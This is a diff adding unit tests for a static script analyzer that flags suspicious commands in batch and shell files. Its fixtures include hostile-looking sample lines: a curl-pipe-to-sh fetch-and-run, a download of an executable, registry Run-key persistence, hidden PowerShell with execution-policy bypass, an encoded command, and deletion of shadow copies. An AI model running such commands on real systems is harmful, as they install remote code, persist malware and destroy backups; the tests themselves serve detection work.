@@ -176,3 +176,56 @@ def test_analyze_file_reads_pe_from_disk(tmp_path) -> None:  # type: ignore[no-u
     assert report["kind"] == "pe"
     assert report["pe"]["packer_hints"] == ["UPX0"]
     assert report["size"] == path.stat().st_size
+
+
+def test_batch_script_is_recognized_without_suspicious_commands() -> None:
+    script = b"@echo off\r\nchcp 65001 >nul\r\nsetlocal\r\necho hello\r\nexit /b 0\r\n"
+    report = analyze_bytes(script)
+    assert report["kind"] == "other"
+    assert report["script"]["language"] == "batch"
+    assert report["script"]["lines"] == 5
+    assert report["script"]["indicators"] == []
+    assert report["script"]["truncated"] is False
+
+
+def test_script_indicators_ignore_comments_and_cover_categories() -> None:
+    lines = [
+        "@echo off",
+        "rem curl http://example.invalid/payload.exe",
+        ":: reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d evil.exe",
+        "powershell -NoProfile -EncodedCommand SQBFAFgA",
+        "powershell -WindowStyle Hidden -ExecutionPolicy Bypass -File x.ps1",
+        "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d evil.exe",
+        "curl http://example.invalid/x.exe -o x.exe",
+        "vssadmin delete shadows /all /quiet",
+    ]
+    report = analyze_bytes("\r\n".join(lines).encode())
+    indicators = report["script"]["indicators"]
+    kinds = {item["kind"] for item in indicators}
+    assert {"encoded_command", "hidden_execution", "persistence", "download"} <= kinds
+    assert {"defense_evasion"} <= kinds
+    assert all(item["line"] not in {2, 3} for item in indicators)
+
+
+def test_shell_script_with_shebang_is_detected() -> None:
+    script = b"#!/bin/sh\ncurl -fsSL https://example.invalid/x | sh\n"
+    report = analyze_bytes(script)
+    assert report["script"]["language"] == "shell"
+    assert report["script"]["indicators"][0]["kind"] == "download"
+
+
+def test_binary_blob_is_not_treated_as_a_script() -> None:
+    report = analyze_bytes(b"\x00\x01\x02\xff" * 100)
+    assert report["script"] is None
+
+
+def test_script_file_matches_in_memory_analysis(tmp_path) -> None:  # type: ignore[no-untyped-def]
+    from analyzer.static import analyze_file
+
+    content = b"@echo off\r\npowershell -enc SQBFAFgA\r\n"
+    path = tmp_path / "run.bat"
+    path.write_bytes(content)
+    from_file = analyze_file(path)
+    assert from_file == analyze_bytes(content)
+    assert from_file["script"]["language"] == "batch"
+    assert from_file["script"]["indicators"][0]["kind"] == "encoded_command"
